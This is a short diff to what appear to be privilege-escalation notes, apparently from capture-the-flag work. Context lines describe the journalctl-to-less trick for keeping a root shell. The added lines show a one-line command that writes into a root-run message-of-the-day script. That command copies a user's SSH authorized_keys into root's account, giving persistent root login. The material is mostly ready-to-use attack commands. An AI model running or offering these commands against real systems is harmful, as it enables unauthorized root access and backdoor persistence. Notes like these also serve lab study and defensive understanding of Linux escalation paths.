@@ -99,3 +99,8 @@ https://gtfobins.github.io/gtfobins/journalctl/
 The trick here is that `journalctrl` will output to stdout if it can fit onto the current page, but into less if it can’t. Since I’m running it with -n 5, that means only five lines come out, so I need to shrink my terminal to smaller than 5 lines, and I’ll get sent into less, still as root.
 
 Start with a small terminal or `stty rows 3`
+
+# Astonishing way to pwn welcome message
+```
+echo "cp /home/sysadmin/.ssh/authorized_keys /root/.ssh/" >> 00-header # /etc/update-motd.d/00-header etc
+```
